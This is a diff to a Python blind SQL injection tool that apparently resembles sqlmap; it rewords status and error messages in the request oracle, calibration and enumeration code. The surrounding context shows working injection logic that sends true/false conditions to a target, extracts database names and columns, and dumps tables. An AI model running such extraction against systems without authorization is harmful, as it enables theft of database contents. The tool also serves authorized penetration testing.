@@ -360,7 +360,7 @@ def _httpOracle(url, data=None, cookie=None, headers=None, string=None, code=Non
 
     if "[INFERENCE]" not in (url + (data or "")) and "*" not in (url + (data or "")):
         url = url + "*"                     # no marker given -> inject at the end of the URL by default
-        print("[i] no injection marker ('*' or '[INFERENCE]') given; defaulting to end of URL: %s" % url)
+        print("[i] no injection marker ('*' or '[INFERENCE]') given, defaulting to the end of URL: %s" % url)
 
     # ONE kept-alive connection reused across every probe. a blind dump is thousands of
     # requests; opening a fresh TCP+TLS handshake per probe (what urlopen does) is ~0.2s of
@@ -436,7 +436,7 @@ def _httpOracle(url, data=None, cookie=None, headers=None, string=None, code=Non
     else:                                                   # auto-calibrate
         (t1, s1), (t2, s2), (f1, sf) = fetch("1=1"), fetch("1=1"), fetch("1=2")
         if t1 is None or t2 is None or f1 is None:
-            raise SystemExit("[!] cannot calibrate oracle: transport failed on a control request")
+            raise SystemExit("[!] cannot compare responses: a control request to the target failed")
         dyn = set(t1.split("\n")) ^ set(t2.split("\n"))     # varies between identical requests -> dynamic
         tc, fc = _clean(t1, "1=1"), _clean(f1, "1=2")
         if s1 == s2 and s1 != sf:                           # (1) HTTP status alone separates true/false
@@ -458,7 +458,7 @@ def _httpOracle(url, data=None, cookie=None, headers=None, string=None, code=Non
             if wanted is None:                              # (3) similarity ratio floor
                 mode, base = "ratio", {"t": tc, "f": fc}
     if string is None:
-        print("[i] calibrated oracle: %s%s" % (mode, (" (%r)" % wanted) if mode in ("code", "autostring") else ""))
+        print("[i] response comparison mode: %s%s" % (mode, (" ('%s')" % wanted) if mode in ("code", "autostring") else ""))
 
     def classify(cond):
         body, status = fetch(cond)
@@ -489,7 +489,7 @@ def _httpOracle(url, data=None, cookie=None, headers=None, string=None, code=Non
             t, f = classify("1=1"), classify("1=2")
             state["dead"] = not (t is True and f is False)
             if state["dead"]:
-                print("[!] oracle controls no longer separate (1=1=%r, 1=2=%r) - suspending" % (t, f))
+                print("[!] responses for true/false checks are no longer distinguishable (1=1: %s, 1=2: %s), suspending" % (t, f))
                 return None
         return classify(cond)
 
@@ -587,7 +587,7 @@ def _report(esp, args):
             # require a byte-exact read, exactly as the sqlmap handler's _safeExtract does.
             cur = r.value if (r and r.exact) else None
             if r and r.value and not r.exact:
-                print("[!] scope database name not byte-exact (%s) - not scoping" % r.integrity)
+                print("[!] current database name could not be retrieved exactly (%s), so enumeration is not restricted to it" % r.integrity)
         except Exception:
             cur = None
         if args.tbl and (args.columns or args.dump):
@@ -612,7 +612,7 @@ def _report(esp, args):
         if not args.tbl:
             print("[!] --columns needs -T <table>")
         else:
-            print("[i] fetching columns for '%s' ..." % args.tbl)
+            print("[i] fetching columns for table '%s' ..." % args.tbl)
             print("[*] columns of %s: %s" % (args.tbl, ", ".join(esp.columns(args.tbl, schema=scope) or ["<none>"])))
     if args.dump:
         if not args.tbl:
@@ -741,8 +741,8 @@ def main(argv=None):
         esp.discover()
         _report(esp, args)
     except RuntimeError as ex:              # unreachable/uninjectable target -> clean message, no traceback
-        print("[!] could not establish a working boolean oracle (%s)" % ex)
-        print("    check the target is reachable and injectable, and the marker/--string/--code are right")
+        print("[!] could not establish a working boolean-based blind injection (%s)" % ex)
+        print("    check that the target is reachable and injectable, and that the marker and options '--string'/'--code' are correct")
         return 1
     except KeyboardInterrupt:               # Ctrl-C mid-extraction -> clean stop, no traceback
         print("\n[!] aborted by user")
